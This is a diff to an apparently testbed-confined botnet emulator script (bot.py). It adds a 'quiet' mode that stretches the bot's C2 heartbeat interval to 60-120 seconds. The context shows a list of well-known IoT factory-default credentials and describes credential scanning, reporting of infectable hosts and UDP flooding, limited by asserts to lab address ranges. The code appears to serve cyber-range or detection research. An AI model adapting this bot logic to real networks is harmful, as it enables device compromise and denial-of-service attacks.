@@ -6,10 +6,11 @@ and tries a few factory-default credentials on open ports, reporting working one
 loader can infect them; and on command a UDP flood towards the run's sink address. Nothing is installed,
 deleted or persisted; the process dies with the testbed.
 
-Usage: python3 bot.py C2_IP C2_PORT NAME LAN_PREFIX (e.g. 10.81.0.)"""
+Usage: python3 bot.py C2_IP C2_PORT NAME LAN_PREFIX [quiet]   (e.g. 10.81.0.; quiet: heartbeat every 60-120 s)"""
 import random, socket, sys, threading, time
 
 C2, PORT, NAME, PFX = sys.argv[1], int(sys.argv[2]), sys.argv[3], sys.argv[4]
+BEAT = (60, 120) if len(sys.argv) > 5 and sys.argv[5] == 'quiet' else (10, 20)
 assert PFX.startswith('10.') and PFX.count('.') == 3, 'scanner is confined to the testbed LAN'
 assert C2.startswith('198.18.') or C2.startswith('198.19.'), 'C2 must be the testbed address'
 CREDS = [('root', 'xc3511'), ('root', 'vizxv'), ('admin', 'admin'), ('root', 'admin'), ('root', '888888'),
@@ -103,7 +104,7 @@ def main():
 
             def beat():
                 while True:
-                    time.sleep(rng.uniform(10, 20)); send(c2, 'PING')
+                    time.sleep(rng.uniform(*BEAT)); send(c2, 'PING')
             threading.Thread(target=beat, daemon=True).start()
             f = c2.makefile()
             for line in f:
